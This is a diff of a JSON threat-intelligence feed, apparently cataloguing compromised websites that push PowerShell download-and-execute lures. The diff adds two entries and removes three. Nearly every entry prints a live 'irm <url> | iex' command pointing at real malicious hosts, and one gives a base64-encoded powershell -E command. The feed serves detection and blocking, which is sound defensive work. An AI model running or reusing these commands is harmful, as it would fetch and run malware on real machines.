@@ -1,5 +1,43 @@
 [
   {
+    "UrlDomain": "igamingukraine.com",
+    "DeliveryUrl": [
+      "prediyama.icu"
+    ],
+    "PayloadUrl": [
+      "https://prediyama.icu/o-r3Ob5c-is157_u=49e7b675a16ea811"
+    ],
+    "IP": [
+      "66.29.148.12"
+    ],
+    "Related": [],
+    "Payload": "irm 'https://prediyama[.]icu/o-r3Ob5c-is157_u=49e7b675a16ea811' | iex;",
+    "ResolvedDownloadUrl": [
+      "https://prediyama.icu/o-r3Ob5c-is157_u=49e7b675a16ea811"
+    ],
+    "ReportId": "cmxs8he5x05nt0oml2lhm2bg4",
+    "ScannedAt": "2026-12-18T00:12:08.364000+00:00"
+  },
+  {
+    "UrlDomain": "www.trailblazersengineers.com",
+    "DeliveryUrl": [
+      "prediyama.icu"
+    ],
+    "PayloadUrl": [
+      "https://prediyama.icu/0256dc8ulcZ5zcB1=1cd2b511cc02581a"
+    ],
+    "IP": [
+      "188.114.97.0"
+    ],
+    "Related": [],
+    "Payload": "irm 'https://prediyama[.]icu/0256dc8ulcZ5zcB1=1cd2b511cc02581a' | iex;",
+    "ResolvedDownloadUrl": [
+      "https://prediyama.icu/0256dc8ulcZ5zcB1=1cd2b511cc02581a"
+    ],
+    "ReportId": "cmxs8h1oh05my0omlwqnr0l6f",
+    "ScannedAt": "2026-12-18T00:11:52.188000+00:00"
+  },
+  {
     "UrlDomain": "mobius.pe",
     "DeliveryUrl": [
       "prediyama.icu"
@@ -2630,68 +2668,5 @@
     ],
     "ReportId": "cmxpfjg1h007j0omlfjlahvwi",
     "ScannedAt": "2026-12-16T01:06:22.895000+00:00"
-  },
-  {
-    "UrlDomain": "neallynninc.com",
-    "DeliveryUrl": [],
-    "PayloadUrl": [
-      "https://gitlab.com/romanturner4675/d99-94a8-4e08-ac22-aad7728c0b47/-/raw/main/8f6-4b6f-9312-fe163f5257ba"
-    ],
-    "IP": [
-      "192.185.146.67"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/romanturner4675/d99-94a8-4e08-ac22-aad7728c0b47/-/raw/main/8f6-4b6f-9312-fe163f5257ba | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/romanturner4675/d99-94a8-4e08-ac22-aad7728c0b47/-/raw/main/8f6-4b6f-9312-fe163f5257ba"
-    ],
-    "ReportId": "cmxpeh5f8005y0omlgftc0f1c",
-    "ScannedAt": "2026-12-16T00:36:36.224000+00:00"
-  },
-  {
-    "UrlDomain": "longtailad.com",
-    "DeliveryUrl": [],
-    "PayloadUrl": [],
-    "IP": [
-      "162.159.137.9"
-    ],
-    "Related": [],
-    "Payload": "powershell powershell -E \"LgAoACcASQAnACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADYAOQApACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADgAOAApACkAKABpAHIAbQAgAHAAbwBzAHQAZQBsAGUAYwB0AGkAbwBuAC4AYwBvAG0AKQAKAAoA\";                                 Submit Request #385i42",
-    "ResolvedDownloadUrl": [],
-    "ReportId": "cmxpeh1mg004k0omlglex193p",
-    "ScannedAt": "2026-12-16T00:36:31.306000+00:00"
-  },
-  {
-    "UrlDomain": "der-kaiser-spricht.net",
-    "DeliveryUrl": [
-      "browser.older-codes.beer"
-    ],
-    "PayloadUrl": [
-      "https://browser.older-codes.beer/ef7c05542fd4ee11"
-    ],
-    "IP": [
-      "91.184.52.20"
-    ],
-    "Related": [
-      {
-        "Value": "https://browser.older-codes.beer/api.php?s=8402fb1338daab6a166e91aa8c92a20798acfa98fb75c5a2&amp;_v=29956356",
-        "Type": "Reference"
-      },
-      {
-        "Value": "https://browser.older-codes.beer/api.php?s=7461e8c0bb505b66188eb183e88b86881ea65d410314faf5",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'browser.older-codes.beer/ef7c05542fd4ee11'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://browser.older-codes.beer/ef7c05542fd4ee11"
-    ],
-    "ReportId": "cmxpegxor003t0omlqg4yek2r",
-    "ScannedAt": "2026-12-16T00:36:26.070000+00:00"
   }
 ]
